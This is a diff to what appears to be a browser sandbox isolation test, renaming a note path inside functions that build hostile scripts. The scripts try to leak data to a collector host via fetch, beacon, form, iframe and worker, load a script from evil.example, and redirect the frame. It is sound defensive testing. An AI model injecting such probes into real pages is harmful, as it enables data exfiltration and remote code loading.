@@ -410,7 +410,7 @@ function hostileScripts(c: string): string {
   tryIt("fetch self", function () { fetch("/healthz?pwned-fetch").then(function () { note("fetch self", "answered"); }, function () { note("fetch self", "refused"); }); });
   tryIt("xhr", function () { var x = new XMLHttpRequest(); x.open("GET", "${c}/xhr"); x.send(); });
   tryIt("image", function () { new Image().src = "${c}/img.png"; });
-  tryIt("image self", function () { new Image().src = "/vault/note.md"; });
+  tryIt("image self", function () { new Image().src = "/library/note.md"; });
   tryIt("script", function () { var s = document.createElement("script"); s.src = "${c}/script.js"; document.head.appendChild(s); });
   tryIt("style", function () { var l = document.createElement("link"); l.rel = "stylesheet"; l.href = "${c}/style.css"; document.head.appendChild(l); });
   tryIt("font", function () { var st = document.createElement("style"); st.textContent = "@font-face{font-family:f;src:url(${c}/font.woff)} #h{font-family:f}"; document.head.appendChild(st); });
@@ -418,7 +418,7 @@ function hostileScripts(c: string): string {
   tryIt("beacon", function () { return navigator.sendBeacon("${c}/beacon", "x"); });
   tryIt("form", function () { var f = document.createElement("form"); f.action = "${c}/form"; f.method = "post"; document.body.appendChild(f); f.submit(); });
   tryIt("iframe", function () { var i = document.createElement("iframe"); i.src = "${c}/iframe"; document.body.appendChild(i); });
-  tryIt("iframe self", function () { var i = document.createElement("iframe"); i.src = "/vault/note.md"; document.body.appendChild(i); });
+  tryIt("iframe self", function () { var i = document.createElement("iframe"); i.src = "/library/note.md"; document.body.appendChild(i); });
   tryIt("worker", function () { new Worker("${c}/worker.js"); });
   tryIt("off-list https", function () { var s = document.createElement("script"); s.src = "https://evil.example/x.js"; document.head.appendChild(s); });
   tryIt("localStorage", function () { var had = localStorage.getItem("k"); localStorage.setItem("k", "v"); return "had " + had; });
@@ -442,7 +442,7 @@ function hostileScripts(c: string): string {
 /** An output that sends its frame elsewhere: this server's routes, the
  * test's server, the top. */
 function wanderer(c: string, where: string): string {
-  return `<div id="w">wanderer</div><script>setTimeout(function () { location.href = ${JSON.stringify(where === "self" ? "/vault/note.md" : `${c}/away`)}; }, 300);</script><meta http-equiv="refresh" content="1; url=/healthz?refresh">`;
+  return `<div id="w">wanderer</div><script>setTimeout(function () { location.href = ${JSON.stringify(where === "self" ? "/library/note.md" : `${c}/away`)}; }, 300);</script><meta http-equiv="refresh" content="1; url=/healthz?refresh">`;
 }
 
 test("an output that tries everything: nothing reaches this server, another host or the page; nothing is kept for the next opening", async ({ page, context }, info) => {
